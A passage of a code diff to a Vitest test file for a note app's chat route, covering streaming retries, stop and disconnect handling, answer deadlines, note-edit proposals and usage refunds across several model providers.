@@ -2,6 +2,7 @@ import { afterEach, beforeEach, describe, expect, it, vi } from "vitest";
 
 const mocks = vi.hoisted(() => ({
   findSession: vi.fn(),
+  findNote: vi.fn(),
   loadProjectContext: vi.fn(),
   loadAttachedNotesContext: vi.fn().mockResolvedValue([]),
   createMessage: vi.fn(),
@@ -11,8 +12,11 @@ const mocks = vi.hoisted(() => ({
   // 生成中に見に行く「停止」の時刻。
   findStop: vi.fn(),
   updateManySession: vi.fn(),
+  // 回答の保存後に一覧の並び順のために更新日時を進める。
+  updateSession: vi.fn<(args: unknown) => Promise<object>>(async () => ({})),
   fetch: vi.fn(),
   findMessages: vi.fn<(args: object) => Promise<never[]>>().mockResolvedValue([]),
+  queryRaw: vi.fn<(query: unknown) => Promise<unknown[]>>(async () => [{ id: "session" }]),
   runPageTool: vi.fn(),
   attachProposals: vi.fn().mockResolvedValue({ count: 0 }),
   consumeUsage: vi.fn().mockResolvedValue({ ok: true, ticket: { buckets: [{ key: "user:user", kind: "chat", day: "2026-01-01" }] } }),
@@ -44,11 +48,11 @@ vi.mock("@/lib/files", () => ({
   validateAttachmentFiles: () => {},
   validateMultipartRequestSize: () => {},
 }));
-vi.mock("@/lib/chat-history", () => ({ buildHistoryInput: async () => [] }));
+vi.mock("@/lib/chat-history", async (importOriginal) => ({ ...await importOriginal<object>(), buildHistoryInput: async () => [] }));
 vi.mock("@/lib/prisma", () => { const prisma: Record<string, unknown> = {
   session: {
     create: async () => ({ id: "session", title: "Test" }),
-    update: async () => ({}),
+    update: mocks.updateSession,
     updateMany: mocks.updateManySession,
     findFirst: mocks.findSession,
     findUnique: mocks.findStop,
@@ -58,14 +62,27 @@ vi.mock("@/lib/prisma", () => { const prisma: Record<string, unknown> = {
     // 回答を保存するときに見る「答えた発言が表示中か」。
     findUnique: async () => ({ active: true }),
   },
-  // 会話の行を押さえる問い合わせ（FOR UPDATE）。
-  $queryRaw: async () => [{ id: "session" }],
+  // 会話の行を押さえる問い合わせ（FOR UPDATE）と、回答が出した提案の読み込み。
+  $queryRaw: mocks.queryRaw,
+  notePage: { findFirst: mocks.findNote },
   noteProposal: { updateMany: mocks.attachProposals },
 };
 prisma.$transaction = async (fn: (tx: unknown) => unknown) => fn(prisma);
 return { prisma, databaseSchema: "notefable" }; });
 
-import { POST } from "./route";
+import { POST, maxDuration } from "./route";
+import { ANSWER_DEADLINE_MS, DRAIN_CUTOFF_MS, SAVE_RESERVE_MS, STOP_DRAIN_GRACE_MS } from "@/lib/chat-tools";
+import { INVALID_TOOL_RESPONSE_MESSAGE } from "@/lib/tool-markup-guard";
+import { UPSTREAM_ERROR_SENTENCES, UPSTREAM_RETRY } from "@/lib/upstream-fetch";
+
+// 送り直しの待ち時間はテストでは 0 にする。
+const retryDefaults = { backoffMs: [...UPSTREAM_RETRY.backoffMs], roundBackoffMs: UPSTREAM_RETRY.roundBackoffMs };
+beforeEach(() => {
+  Object.assign(UPSTREAM_RETRY, { backoffMs: [0, 0], roundBackoffMs: 0 });
+  // 回答ごとの chat.answer ログ（console.info）でテストの出力を埋めない。
+  vi.spyOn(console, "info").mockImplementation(() => {});
+});
+afterEach(() => { Object.assign(UPSTREAM_RETRY, retryDefaults); });
 
 // 履歴の読み込み（本文を選ぶ問い合わせ）。会話の木の読み込み（parentId を選ぶ）とは別。
 function historyQuery() {
@@ -73,7 +90,8 @@ function historyQuery() {
 }
 
 async function send(events: unknown[]) {
-  mocks.fetch.mockResolvedValue(new Response(events.map((e) => `data: ${JSON.stringify(e)}\n\n`).join("")));
+  // 送り直しでも読めるよう、呼ばれるたびに新しい本文を返す。
+  mocks.fetch.mockImplementation(async () => new Response(events.map((e) => `data: ${JSON.stringify(e)}\n\n`).join("")));
   const form = new FormData();
   form.set("message", "Apple Watchで中国語を入力するには？");
   form.set("model", "deepseek-flash");
@@ -118,7 +136,7 @@ describe("DeepSeek chat response boundary", () => {
     expect(historyQuery()).not.toHaveProperty("take");
     const saved = mocks.createMessage.mock.calls.at(-1)?.[0].data;
     expect(JSON.parse(saved.activity)).toEqual([
-      { id: "ws_ds_1", kind: "web", status: "done",
+      { id: "0-0:ws_ds_1", kind: "web", status: "done",
         action: { kind: "search", queries: ["Apple Watch 中国語 入力"], sources: ["https://support.apple.com/zh-cn"] } },
     ]);
   });
@@ -155,8 +173,11 @@ describe("DeepSeek chat response boundary", () => {
     ])).toContain("Request failed:");
     const saved = mocks.createMessage.mock.calls.at(-1)?.[0].data;
     expect(JSON.parse(saved.activity)).toEqual([
-      { id: "r1:0", kind: "thought", text: "考え中" },
-      { id: "request-failure", kind: "failure", offset: 0, detail: "DeepSeek stream ended before completion. Please retry." },
+      // 何も見せないまま切れたラウンドは 2 回まで送り直す。送り直す前の試行の推論は保存しないので、最後の試行の分だけが残る。
+      // 途中経過の ID はラウンドと試行ごとに分ける（ここは 0 ラウンド目の 3 回目の試行）。
+      { id: "0-2:r1:0", kind: "thought", text: "考え中" },
+      // それでも切れたら、接続の途切れとして伝える。
+      { id: "request-failure", kind: "failure", offset: 0, detail: UPSTREAM_ERROR_SENTENCES.network },
     ]);
     expect(saved.thinkingMs).toEqual(expect.any(Number));
     // 推論はモデルへ戻さない: 履歴取得は activity / thinkingMs を select しない。
@@ -307,20 +328,117 @@ describe("OpenAI web search", () => {
     expect(body.reasoning).toEqual({ effort: "high", summary: "auto" });
     expect(body.include).toEqual(["reasoning.encrypted_content", "web_search_call.action.sources"]);
     expect(events.filter((event) => typeof event !== "string").map((event) => event.activity)).toEqual([
-      { type: "thought", id: "rs_1:0", delta: "**Checking**" },
-      { type: "web", id: "ws_1", status: "running" },
-      { type: "web", id: "ws_1", status: "done",
+      { type: "thought", id: "0-0:rs_1:0", delta: "**Checking**" },
+      { type: "web", id: "0-0:ws_1", status: "running" },
+      { type: "web", id: "0-0:ws_1", status: "done",
         action: { kind: "search", queries: ["next 16"], sources: ["https://nextjs.org/blog/next-16"] } },
     ]);
     const saved = mocks.createMessage.mock.calls.at(-1)?.[0].data;
     expect(saved.content).toBe("回答");
     // 途中経過は回答と一緒に保存し、再読み込み後も見られるようにする。
     expect(JSON.parse(saved.activity)).toEqual([
-      { id: "rs_1:0", kind: "thought", text: "**Checking**" },
-      { id: "ws_1", kind: "web", status: "done",
+      { id: "0-0:rs_1:0", kind: "thought", text: "**Checking**" },
+      { id: "0-0:ws_1", kind: "web", status: "done",
         action: { kind: "search", queries: ["next 16"], sources: ["https://nextjs.org/blog/next-16"] } },
     ]);
     expect(saved.thinkingMs).toEqual(expect.any(Number));
+  });
+
+  it("does not save the reasoning and searches of a round that failed and was sent again", async () => {
+    const stream = (events: object[]) => new Response(events.map((event) => `data: ${JSON.stringify(event)}\n\n`).join(""));
+    const search = (id: string) => ({ type: "response.output_item.done", item: { id, type: "web_search_call", status: "completed",
+      action: { type: "search", query: "q", sources: [{ type: "url", url: "https://example.com/" }] } } });
+    mocks.fetch
+      .mockResolvedValueOnce(stream([
+        { type: "response.reasoning_summary_text.delta", item_id: "rs_1", summary_index: 0, delta: "First try" },
+        search("ws_1"),
+        { type: "error", error: { type: "server_error", message: "boom" } },
+      ]))
+      .mockResolvedValueOnce(stream([
+        { type: "response.reasoning_summary_text.delta", item_id: "rs_2", summary_index: 0, delta: "Second try" },
+        search("ws_2"),
+        { type: "response.output_text.delta", delta: "回答" },
+        { type: "response.completed" },
+      ]));
+    const form = new FormData();
+    form.set("message", "search it");
+    form.set("model", "gpt-6-luna");
+    form.set("sessionId", "existing");
+    form.set("webSearch", "auto");
+    const response = await POST(new Request("http://localhost/api/chat", { method: "POST", body: form }));
+    const raw = await response.text();
+    expect(mocks.fetch).toHaveBeenCalledTimes(2);
+    // 送り直しの合図は内部用：画面へは流さない。
+    expect(raw).not.toContain("notefable.discard_activity");
+    const saved = mocks.createMessage.mock.calls.at(-1)?.[0].data;
+    expect(saved.content).toBe("回答");
+    expect(JSON.parse(saved.activity).map((step: { id: string }) => step.id)).toEqual(["0-1:rs_2:0", "0-1:ws_2"]);
+  });
+
+  // 1 回目の試行：推論を流してから失敗する。本文は閉じない（失敗のあとにループが読み取りを取り消す）。取り消されたら onCancel を呼ぶ。
+  const failingTry = (onCancel: () => void = () => {}) => new Response(new ReadableStream<Uint8Array>({
+    start(controller) {
+      controller.enqueue(new TextEncoder().encode([
+        { type: "response.reasoning_summary_text.delta", item_id: "rs_1", summary_index: 0, delta: "First try" },
+        { type: "error", error: { type: "server_error", message: "boom" } },
+      ].map((event) => `data: ${JSON.stringify(event)}\n\n`).join("")));
+    },
+    cancel: onCancel,
+  }));
+  const postLeaving = (signal: AbortSignal) => {
+    const form = new FormData();
+    form.set("message", "search it");
+    form.set("model", "gpt-6-luna");
+    form.set("sessionId", "existing");
+    form.set("webSearch", "auto");
+    return POST(new Request("http://localhost/api/chat", { method: "POST", body: form, signal }));
+  };
+
+  it("does not save the failed try's reasoning when the reader leaves while the round waits to be sent again", async () => {
+    // 送り直しの合図は、送り直す前の待ちに入る前に出る。切断はその待ちの間に来る：失敗した試行の取り消しから、
+    // 待ちに入るまでは同じ流れ（タイマーをはさまない）なので、取り消しの直後のタイマーで切れば待ちの間になる。
+    Object.assign(UPSTREAM_RETRY, { roundBackoffMs: 60_000 });
+    const abort = new AbortController();
+    // ほかのテストが積んだ応答を使わない。2 回目の要求は来ないはず（来たら失敗させる）。
+    mocks.fetch.mockReset();
+    mocks.fetch.mockRejectedValue(new Error("unexpected second request"));
+    // 切る前にメモリを回収させる。request はテストの側で持たないので、ルートが回答の終わりまで request を持っていないと、
+    // Node の Request は回収されて request.signal へ切断を伝えなくなる（送り直しの待ちが続いて時間切れになる）。
+    const { setFlagsFromString } = await import("node:v8");
+    const { runInNewContext } = await import("node:vm");
+    setFlagsFromString("--expose-gc");
+    const collectGarbage = runInNewContext("gc") as () => void;
+    mocks.fetch.mockResolvedValueOnce(failingTry(() => {
+      setTimeout(async () => {
+        for (let i = 0; i < 3; i++) {
+          collectGarbage();
+          await new Promise((resolve) => setImmediate(resolve));
+        }
+        abort.abort();
+      }, 0);
+    }));
+    await (await postLeaving(abort.signal)).text();
+    expect(mocks.fetch).toHaveBeenCalledOnce();
+    const saved = mocks.createMessage.mock.calls.at(-1)?.[0].data;
+    expect(saved.content).toBe("Request failed: The connection was closed before the answer finished.");
+    expect(JSON.parse(saved.activity).map((step: { id: string }) => step.id)).toEqual(["request-failure"]);
+  });
+
+  it("drops the failed try's reasoning even when the reader leaves before the route reads the discard", async () => {
+    // 送り直しを決めたログ（送り直しの合図の直前）で切る：合図は、止めたあとの読み残しとして届く。
+    Object.assign(UPSTREAM_RETRY, { roundBackoffMs: 60_000 });
+    const abort = new AbortController();
+    vi.spyOn(console, "error").mockImplementation((line: unknown) => {
+      if (typeof line === "string" && line.includes('"evt":"upstream.error"') && line.includes('"retried":true')) abort.abort();
+    });
+    mocks.fetch.mockReset();
+    mocks.fetch.mockRejectedValue(new Error("unexpected second request"));
+    mocks.fetch.mockResolvedValueOnce(failingTry());
+    await (await postLeaving(abort.signal)).text();
+    expect(mocks.fetch).toHaveBeenCalledOnce();
+    const saved = mocks.createMessage.mock.calls.at(-1)?.[0].data;
+    expect(saved.content).toBe("Request failed: The connection was closed before the answer finished.");
+    expect(JSON.parse(saved.activity).map((step: { id: string }) => step.id)).toEqual(["request-failure"]);
   });
 });
 
@@ -467,6 +585,60 @@ describe("Claude chat response boundary", () => {
     mocks.findStop.mockResolvedValue({ stopRequestedAt: null });
     expect(text).not.toContain("Request failed");
     expect(mocks.createMessage.mock.calls.map(([arg]) => arg.data.role)).toEqual(["USER"]);
+    expect(mocks.refundUsage).toHaveBeenCalledOnce();
+  });
+
+  // 画像の書き方かどうかを決めるために待っていた末尾は、停止のあとに流さない（見えていない分は保存も、回数の判定にも使わない）。
+  const streamedText = (raw: string) => raw.split("\n").filter((line) => line.startsWith("data: "))
+    .map((line) => JSON.parse(line.slice(6))).filter((data) => typeof data === "string").join("");
+
+  it("sends no held-back text after stop, and gives the send back when nothing had been shown", async () => {
+    streamUntilStopped("![chart");
+    const form = new FormData();
+    form.set("message", "hi");
+    form.set("model", "claude-haiku-5-5");
+    form.set("sessionId", "existing");
+    const raw = await (await POST(new Request("http://localhost/api/chat", { method: "POST", body: form }))).text();
+    mocks.findStop.mockResolvedValue({ stopRequestedAt: null });
+    expect(streamedText(raw)).toBe("");
+    expect(mocks.createMessage.mock.calls.map(([arg]) => arg.data.role)).toEqual(["USER"]);
+    expect(mocks.refundUsage).toHaveBeenCalledOnce();
+  });
+
+  it("saves only the text that was shown before stop", async () => {
+    streamUntilStopped("Hello ![chart");
+    const form = new FormData();
+    form.set("message", "hi");
+    form.set("model", "claude-haiku-5-5");
+    form.set("sessionId", "existing");
+    const raw = await (await POST(new Request("http://localhost/api/chat", { method: "POST", body: form }))).text();
+    mocks.findStop.mockResolvedValue({ stopRequestedAt: null });
+    expect(streamedText(raw)).toBe("Hello ");
+    expect(mocks.createMessage.mock.calls.at(-1)?.[0].data).toMatchObject({ role: "ASSISTANT", content: "Hello " });
+    expect(mocks.refundUsage).not.toHaveBeenCalled();
+  });
+
+  it("does not count held-back text that never reached a reader who left as delivered", async () => {
+    const encoder = new TextEncoder();
+    let started!: () => void;
+    const upstreamStarted = new Promise<void>((resolve) => { started = resolve; });
+    mocks.fetch.mockImplementationOnce(async (_url, options) => new Response(new ReadableStream<Uint8Array>({ start(controller) {
+      controller.enqueue(encoder.encode(`data: ${JSON.stringify({ type: "content_block_start", index: 0, content_block: { type: "text", text: "" } })}\n\n`));
+      controller.enqueue(encoder.encode(`data: ${JSON.stringify({ type: "content_block_delta", index: 0, delta: { type: "text_delta", text: "![chart" } })}\n\n`));
+      options.signal.addEventListener("abort", () => controller.close(), { once: true });
+      started();
+    } })));
+    const form = new FormData();
+    form.set("message", "hi");
+    form.set("model", "claude-haiku-5-5");
+    form.set("sessionId", "existing");
+    const response = await POST(new Request("http://localhost/api/chat", { method: "POST", body: form }));
+    await upstreamStarted;
+    await new Promise((resolve) => setTimeout(resolve, 30));
+    // 読み手が去った（切断）。
+    await response.body!.cancel();
+    await vi.waitFor(() => expect(mocks.createMessage.mock.calls.map(([arg]) => arg.data.role)).toEqual(["USER", "ASSISTANT"]));
+    expect(mocks.createMessage.mock.calls.at(-1)?.[0].data.content).toBe("Request failed: The connection was closed before the answer finished.");
     expect(mocks.refundUsage).toHaveBeenCalledOnce();
   });
 
@@ -712,7 +884,7 @@ describe("chats inside a project", () => {
     expect(prompt).not.toContain("Project instructions");
     expect(prompt).not.toContain("SECRET-BODY");
     expect(events.some((event) => typeof event !== "string")).toBe(false);
-    expect(console.error).toHaveBeenCalledWith("Failed to load project context", expect.any(String));
+    expect(console.error).toHaveBeenCalledWith(expect.stringContaining('"evt":"chat.project_context_unavailable"'));
     const saved = mocks.createMessage.mock.calls.at(-1)?.[0].data;
     expect(saved.content).toBe("回答");
     expect(saved.activity).toBeUndefined();
@@ -940,5 +1112,883 @@ describe("editing a message and regenerating an answer", () => {
     await post({ regenerate: "a1" });
     expect(mocks.createMessage.mock.calls[0][0].data).toMatchObject({ role: "ASSISTANT", parentId: "u1", active: false });
     expect(mocks.updateManyMessage).not.toHaveBeenCalled();
+  });
+});
+
+describe("answer budget and failures in the chat route", () => {
+  beforeEach(() => {
+    vi.clearAllMocks();
+    vi.stubGlobal("fetch", mocks.fetch);
+    vi.spyOn(console, "error").mockImplementation(() => {});
+    vi.spyOn(console, "info").mockImplementation(() => {});
+    mocks.createMessage.mockResolvedValue({ id: "message" });
+    mocks.findStop.mockResolvedValue({ stopRequestedAt: null });
+  });
+  afterEach(() => {
+    vi.useRealTimers();
+    mocks.runPageTool.mockReset();
+    mocks.findNote.mockReset();
+  });
+
+  const sse = (events: unknown[]) => new Response(events.map((event) => `data: ${JSON.stringify(event)}\n\n`).join(""));
+  const call = (id: string, name: string, args: object) => ({ type: "function_call", id: `fc_${id}`, call_id: id, name, arguments: JSON.stringify(args) });
+  const toolRound = (calls: object[]) => sse([...calls.map((item) => ({ type: "response.output_item.done", item })), { type: "response.completed", response: { output: calls } }]);
+  const answerRound = (text: string) => sse([...(text ? [{ type: "response.output_text.delta", delta: text }] : []), { type: "response.completed", response: { output: [] } }]);
+  const post = async (model: string) => {
+    const form = new FormData();
+    form.set("message", "edit my note");
+    form.set("model", model);
+    form.set("sessionId", "existing");
+    form.set("webSearch", "off");
+    return (await POST(new Request("http://localhost/api/chat", { method: "POST", body: form }))).text();
+  };
+  const toolOutputs = (callIndex: number) => JSON.parse(mocks.fetch.mock.calls[callIndex][1].body).input
+    .filter((item: { type?: string }) => item.type === "function_call_output");
+
+  it("does not make a second proposal for a page whose first proposal from this answer is still pending", async () => {
+    mocks.fetch.mockResolvedValueOnce(toolRound([
+      call("c1", "propose_note_edit", { noteId: "p1", version: 1, edits: "first" }),
+      call("c2", "propose_note_edit", { noteId: " p1 ", version: 1, edits: "second" }),
+      call("c3", "propose_note_edit", { noteId: "p2", version: 1, edits: "other page" }),
+    ])).mockResolvedValueOnce(answerRound("Proposed."));
+    mocks.runPageTool.mockImplementation(async (_name: string, args: { noteId: string }) => ({
+      content: "proposed", label: "Proposed", events: [{ type: "notefable.proposal", id: `pr-${args.noteId}`, pageId: args.noteId, status: "pending" }],
+    }));
+    await post("gpt-6-luna");
+    expect(mocks.runPageTool.mock.calls.map(([, args]) => (args as { edits: string }).edits)).toEqual(["first", "other page"]);
+    const results = toolOutputs(1);
+    expect(results[1].output).toContain("still waiting for the user");
+    expect(results[2].output).toBe("proposed");
+    expect(mocks.attachProposals).toHaveBeenCalledWith({ where: { id: { in: ["pr-p1", "pr-p2"] }, userId: "user" }, data: { messageId: "message" } });
+  });
+
+  it("allows another proposal for a page once the first one was applied automatically", async () => {
+    mocks.fetch.mockResolvedValueOnce(toolRound([
+      call("c1", "propose_note_edit", { noteId: "p1", version: 1, edits: "first" }),
+      call("c2", "propose_note_edit", { noteId: "p1", version: 2, edits: "second" }),
+    ])).mockResolvedValueOnce(answerRound("Done."));
+    mocks.runPageTool.mockImplementation(async (_name: string, args: { edits: string }) => ({
+      content: "applied", label: "Applied", events: [{ type: "notefable.proposal", id: `pr-${args.edits}`, pageId: "p1", status: "applied" }],
+    }));
+    await post("gpt-6-luna");
+    expect(mocks.runPageTool).toHaveBeenCalledTimes(2);
+  });
+
+  const claudeRounds = () => [
+    sse([
+      { type: "content_block_start", index: 0, content_block: { type: "tool_use", id: "t1", name: "propose_note_create", input: {} } },
+      { type: "content_block_delta", index: 0, delta: { type: "input_json_delta", partial_json: '{"title":"New"}' } },
+      { type: "content_block_stop", index: 0 },
+      { type: "message_delta", delta: { stop_reason: "tool_use" } }, { type: "message_stop" },
+    ]),
+    sse([{ type: "message_delta", delta: { stop_reason: "end_turn" } }, { type: "message_stop" }]),
+  ];
+  const responsesRounds = () => [toolRound([call("c1", "propose_note_create", { title: "New" })]), answerRound("")];
+
+  it.each([
+    ["gpt-6-luna", responsesRounds],
+    ["deepseek-flash", responsesRounds],
+    ["claude-haiku-5-5", claudeRounds],
+  ])("%s keeps an answer that only made a proposal as a normal answer", async (model, rounds) => {
+    for (const response of rounds()) mocks.fetch.mockResolvedValueOnce(response);
+    mocks.runPageTool.mockResolvedValue({ content: "proposed", label: "Proposed", events: [{ type: "notefable.create_proposal", id: "pr1" }] });
+    const raw = await post(model);
+    expect(raw).not.toContain("Request failed");
+    expect(mocks.createMessage.mock.calls.at(-1)?.[0].data).toMatchObject({ role: "ASSISTANT", content: "" });
+    expect(mocks.refundUsage).not.toHaveBeenCalled();
+    expect(mocks.attachProposals).toHaveBeenCalledWith({ where: { id: { in: ["pr1"] }, userId: "user" }, data: { messageId: "message" } });
+  });
+
+  it("stops an answer at the deadline, keeps what arrived and says it took too long", async () => {
+    vi.useFakeTimers({ toFake: ["setTimeout", "clearTimeout", "setInterval", "clearInterval", "Date"] });
+    const encoder = new TextEncoder();
+    let started!: () => void;
+    const upstreamStarted = new Promise<void>((resolve) => { started = resolve; });
+    mocks.fetch.mockImplementationOnce(async (_url: string, options: { signal: AbortSignal }) => new Response(new ReadableStream<Uint8Array>({ start(controller) {
+      controller.enqueue(encoder.encode(`data: ${JSON.stringify({ type: "response.output_text.delta", delta: "Partial" })}\n\n`));
+      options.signal.addEventListener("abort", () => controller.error(new DOMException("Aborted", "AbortError")), { once: true });
+      started();
+    } })));
+    const reading = post("gpt-6-luna");
+    await upstreamStarted;
+    await vi.advanceTimersByTimeAsync(ANSWER_DEADLINE_MS);
+    const raw = await reading;
+    const deadline = "This answer took too long and was stopped. Ask for a smaller part, or try again.";
+    expect(raw).toContain(deadline);
+    const saved = mocks.createMessage.mock.calls.at(-1)?.[0].data;
+    expect(saved.content).toMatch(/^Partial\n\n.*This answer took too long/);
+    expect(JSON.parse(saved.activity).at(-1)).toMatchObject({ kind: "failure", detail: deadline });
+    // 本文が届いていたので回数は戻さない。
+    expect(mocks.refundUsage).not.toHaveBeenCalled();
+  });
+
+  // 停止のあとも、実行中の提案のツールは最後まで実行される。その提案を画面へ届け、回答に紐付け、回数も戻さない。
+  const createdProposal = { content: "proposed", label: "Proposed", events: [{ type: "notefable.create_proposal", id: "pr1", title: "New", content: "x", proposed: { title: "New", blocks: [] } }] };
+  // 停止が上流への要求まで届いた（ツールが止められる側になった）ところまで待つ。
+  const stopReached = () => {
+    const signal = (mocks.fetch.mock.calls[0][1] as { signal: AbortSignal }).signal;
+    return new Promise<void>((resolve) => { if (signal.aborted) resolve(); else signal.addEventListener("abort", () => resolve(), { once: true }); });
+  };
+  const proposeAfterStop = async () => {
+    mocks.findStop.mockResolvedValue({ stopRequestedAt: new Date() });
+    await stopReached();
+    await new Promise((resolve) => setTimeout(resolve, 30));
+    return createdProposal;
+  };
+
+  it("waits for a proposal that was being made when stop was pressed, delivers it and keeps the send counted", async () => {
+    mocks.fetch.mockResolvedValueOnce(toolRound([call("c1", "propose_note_create", { title: "New" })]));
+    mocks.runPageTool.mockImplementationOnce(proposeAfterStop);
+    const raw = await post("gpt-6-luna");
+    expect(raw).toContain('"id":"pr1"');
+    expect(raw).not.toContain("Request failed");
+    expect(mocks.refundUsage).not.toHaveBeenCalled();
+    expect(mocks.createMessage.mock.calls.at(-1)?.[0].data).toMatchObject({ role: "ASSISTANT", content: "" });
+    expect(mocks.attachProposals).toHaveBeenCalledWith({ where: { id: { in: ["pr1"] }, userId: "user" }, data: { messageId: "message" } });
+  });
+
+  // 終わらない提案のツール。渡された文脈（待つのをやめた合図を含む）を取っておく。
+  const stalledProposal = () => {
+    const seen: { signal?: AbortSignal } = {};
+    let running!: () => void;
+    const started = new Promise<void>((resolve) => { running = resolve; });
+    mocks.runPageTool.mockImplementationOnce((_name: string, _args: unknown, ctx: { signal?: AbortSignal }) => {
+      seen.signal = ctx.signal;
+      running();
+      return new Promise(() => {});
+    });
+    return { seen, started };
+  };
+  const assistantSaves = () => mocks.createMessage.mock.calls.map(([arg]) => arg.data).filter((data) => data.role === "ASSISTANT");
+
+  it("keeps the save reserve between the drain cutoff and the function limit", () => {
+    expect(maxDuration * 1000 - DRAIN_CUTOFF_MS).toBe(SAVE_RESERVE_MS);
+    expect(DRAIN_CUTOFF_MS).toBeGreaterThan(ANSWER_DEADLINE_MS);
+  });
+
+  it("stops waiting for a stalled proposal at the cutoff after the deadline and saves before the function limit", async () => {
+    vi.useFakeTimers({ toFake: ["setTimeout", "clearTimeout", "setInterval", "clearInterval", "Date"] });
+    const startedAt = Date.now();
+    mocks.fetch.mockResolvedValueOnce(toolRound([call("c1", "propose_note_create", { title: "New" })]));
+    const tool = stalledProposal();
+    let savedAt = 0;
+    mocks.createMessage.mockImplementation(async ({ data }: { data: { role: string } }) => {
+      if (data.role === "ASSISTANT") savedAt = Date.now();
+      return { id: "message" };
+    });
+    let finished = false;
+    const reading = post("gpt-6-luna").finally(() => { finished = true; });
+    await tool.started;
+    await vi.advanceTimersByTimeAsync(ANSWER_DEADLINE_MS + 1_000);
+    // 期限のあとも、実行中の提案のツールは待つ上限まで待つ。
+    expect(finished).toBe(false);
+    expect(tool.seen.signal?.aborted).toBe(false);
+    await vi.advanceTimersByTimeAsync(DRAIN_CUTOFF_MS - ANSWER_DEADLINE_MS);
+    expect(finished).toBe(true);
+    // ツールにも、もう待っていないことを知らせる（新しく保存・適用しないように）。
+    expect(tool.seen.signal?.aborted).toBe(true);
+    expect(await reading).toContain("This answer took too long and was stopped.");
+    expect(assistantSaves()).toHaveLength(1);
+    expect(savedAt - startedAt).toBeLessThanOrEqual(DRAIN_CUTOFF_MS);
+    // 本文も提案も届かなかったので回数を戻す。
+    expect(mocks.refundUsage).toHaveBeenCalledOnce();
+    const answerLine = vi.mocked(console.error).mock.calls.map(([line]) => String(line)).find((line) => line.includes('"evt":"chat.answer"'));
+    expect(JSON.parse(answerLine!)).toMatchObject({ outcome: "deadline", drainCut: true });
+  });
+
+  it.each(["stop", "disconnect"])("waits only a short grace for a stalled proposal after %s, then saves what arrived", async (how) => {
+    vi.useFakeTimers({ toFake: ["setTimeout", "clearTimeout", "setInterval", "clearInterval", "Date"] });
+    const item = call("c1", "propose_note_create", { title: "New" });
+    mocks.fetch.mockResolvedValueOnce(sse([
+      { type: "response.output_text.delta", delta: "Working on it." },
+      { type: "response.output_item.done", item },
+      { type: "response.completed", response: { output: [item] } },
+    ]));
+    const tool = stalledProposal();
+    const abort = new AbortController();
+    const form = new FormData();
+    form.set("message", "edit my note");
+    form.set("model", "gpt-6-luna");
+    form.set("sessionId", "existing");
+    form.set("webSearch", "off");
+    let finished = false;
+    const reading = POST(new Request("http://localhost/api/chat", { method: "POST", body: form, signal: abort.signal }))
+      .then((response) => response.text()).finally(() => { finished = true; });
+    await tool.started;
+    try {
+      if (how === "stop") mocks.findStop.mockResolvedValue({ stopRequestedAt: new Date() });
+      else abort.abort();
+      // 停止は 1 秒おきに見に行く。そのあとは短い猶予だけ待つ。
+      await vi.advanceTimersByTimeAsync(1_000 + STOP_DRAIN_GRACE_MS + 500);
+      expect(finished).toBe(true);
+      expect(tool.seen.signal?.aborted).toBe(true);
+      await reading;
+      expect(assistantSaves().map((data) => data.content)).toEqual([
+        how === "stop" ? "Working on it." : "Working on it.\n\nRequest failed: The connection was closed before the answer finished.",
+      ]);
+      expect(mocks.refundUsage).not.toHaveBeenCalled();
+    } finally {
+      mocks.findStop.mockResolvedValue({ stopRequestedAt: null });
+    }
+  });
+
+  it("after the deadline, still waits past the stop grace for a proposal that finishes before the cutoff, and keeps it", async () => {
+    vi.useFakeTimers({ toFake: ["setTimeout", "clearTimeout", "setInterval", "clearInterval", "Date"] });
+    mocks.fetch.mockResolvedValueOnce(toolRound([call("c1", "propose_note_create", { title: "New" })]));
+    let finishTool!: () => void;
+    let running!: () => void;
+    const started = new Promise<void>((resolve) => { running = resolve; });
+    mocks.runPageTool.mockImplementationOnce(() => {
+      running();
+      return new Promise((resolve) => { finishTool = () => resolve(createdProposal); });
+    });
+    let finished = false;
+    const reading = post("gpt-6-luna").finally(() => { finished = true; });
+    await started;
+    // 期限から停止の猶予より長く過ぎても、待つ上限の前ならまだ待つ。
+    await vi.advanceTimersByTimeAsync(ANSWER_DEADLINE_MS + STOP_DRAIN_GRACE_MS + 2_000);
+    expect(finished).toBe(false);
+    finishTool();
+    await vi.advanceTimersByTimeAsync(100);
+    expect(finished).toBe(true);
+    const raw = await reading;
+    expect(raw).toContain('"id":"pr1"');
+    expect(raw).toContain("This answer took too long and was stopped.");
+    expect(mocks.attachProposals).toHaveBeenCalledWith({ where: { id: { in: ["pr1"] }, userId: "user" }, data: { messageId: "message" } });
+    expect(mocks.refundUsage).not.toHaveBeenCalled();
+    const answerLine = vi.mocked(console.error).mock.calls.map(([line]) => String(line)).find((line) => line.includes('"evt":"chat.answer"'));
+    expect(JSON.parse(answerLine!)).toMatchObject({ outcome: "deadline" });
+    expect(JSON.parse(answerLine!)).not.toHaveProperty("drainCut");
+  });
+
+  it("waits only a short grace for a stalled Claude proposal after stop and gives the send back when nothing was shown", async () => {
+    vi.useFakeTimers({ toFake: ["setTimeout", "clearTimeout", "setInterval", "clearInterval", "Date"] });
+    mocks.fetch.mockResolvedValueOnce(claudeRounds()[0]);
+    const tool = stalledProposal();
+    let finished = false;
+    const reading = post("claude-haiku-5-5").finally(() => { finished = true; });
+    await tool.started;
+    try {
+      mocks.findStop.mockResolvedValue({ stopRequestedAt: new Date() });
+      await vi.advanceTimersByTimeAsync(1_000 + STOP_DRAIN_GRACE_MS + 500);
+      expect(finished).toBe(true);
+      expect(tool.seen.signal?.aborted).toBe(true);
+      await reading;
+      expect(assistantSaves()).toEqual([]);
+      expect(mocks.refundUsage).toHaveBeenCalledOnce();
+    } finally {
+      mocks.findStop.mockResolvedValue({ stopRequestedAt: null });
+    }
+  });
+
+  it("does not bind or count a proposal that finishes only after the wait for it was cut off", async () => {
+    vi.useFakeTimers({ toFake: ["setTimeout", "clearTimeout", "setInterval", "clearInterval", "Date"] });
+    mocks.fetch.mockResolvedValueOnce(toolRound([call("c1", "propose_note_create", { title: "New" })]));
+    // 保存の途中で打ち切られ、打ち切りの直後に保存が終わる提案のツール。
+    let running!: () => void;
+    const started = new Promise<void>((resolve) => { running = resolve; });
+    mocks.runPageTool.mockImplementationOnce((_name: string, _args: unknown, ctx: { signal: AbortSignal }) => {
+      running();
+      return new Promise((resolve) => { ctx.signal.addEventListener("abort", () => resolve(createdProposal), { once: true }); });
+    });
+    let finished = false;
+    const reading = post("gpt-6-luna").finally(() => { finished = true; });
+    await started;
+    try {
+      mocks.findStop.mockResolvedValue({ stopRequestedAt: new Date() });
